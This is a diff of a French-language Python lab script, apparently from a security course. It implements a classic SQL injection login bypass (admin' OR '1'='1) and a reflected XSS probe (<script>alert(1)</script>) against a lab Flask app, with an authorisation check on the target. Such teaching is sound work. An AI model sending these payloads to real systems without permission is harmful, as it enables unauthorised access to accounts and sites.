@@ -1,27 +1,28 @@
-"""Attaque 4 — Injections Web SQLi et XSS (A COMPLETER en semaine 2).
-Objectif : envoyer des charges utiles connues a l'application Flask et verifier l'effet.
-
-Etapes a implementer avec requests :
-  SQL Injection (sur POST /login) :
-    1. assert_authorized(TARGET)
-    2. payload classique : username="admin' OR '1'='1" , password="x"
-    3. requests.post(f"http://{TARGET}:{WEB_PORT}/login", data=...)
-    4. si la reponse est 200/ok => l'injection a contourne l'authentification.
-  XSS (sur GET /search) :
-    5. payload : q="<script>alert(1)</script>"
-    6. verifier si le script est renvoye tel quel dans la reponse (reflechi).
-"""
+"""Attaque 4 — Injections Web SQLi et XSS sur l'application Flask (laboratoire)."""
+import requests
 from config import TARGET, WEB_PORT, assert_authorized
-# import requests
+
+BASE = f"http://{TARGET}:{WEB_PORT}"
+
 
 def sqli_login(target):
     assert_authorized(target)
-    raise NotImplementedError("A implementer en semaine 2 — voir les etapes ci-dessus.")
+    print("[sqli] Tentative de contournement sur /login...")
+    payload = {"username": "admin' OR '1'='1", "password": "x"}
+    r = requests.post(f"{BASE}/login", data=payload, timeout=5)
+    print(f"  code {r.status_code} | {r.text.strip()}")
+    print("  [+] INJECTION REUSSIE" if r.status_code == 200 and "ok" in r.text else "  [-] bloquee")
+
 
 def xss_search(target):
     assert_authorized(target)
-    raise NotImplementedError("A implementer en semaine 2 — voir les etapes ci-dessus.")
+    print("[xss] Envoi d'une charge XSS sur /search...")
+    payload = "<script>alert(1)</script>"
+    r = requests.get(f"{BASE}/search", params={"q": payload}, timeout=5)
+    print("  [+] XSS REFLECHI" if payload in r.text else "  [-] neutralise")
+
 
 if __name__ == "__main__":
     sqli_login(TARGET)
+    print("-" * 50)
     xss_search(TARGET)
